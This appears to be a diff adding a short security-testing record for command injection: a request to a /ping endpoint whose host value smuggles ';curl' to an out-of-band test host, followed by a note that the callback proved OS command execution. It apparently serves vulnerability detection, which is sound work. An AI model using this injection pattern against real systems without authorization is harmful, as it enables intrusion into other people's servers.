@@ -1,0 +1,8 @@
+$ GET /ping?host=127.0.0.1;curl http://rdq7f3a2k9z.oob.marker.test/
+
+HTTP/1.1 200 OK
+
+(request accepted; see the collaborator capture below)
+
+--- TP SHAPE ---
+the injected ;curl produced an attributable OOB HTTP callback carrying the unique token from the target egress, proving OS command execution (benign).
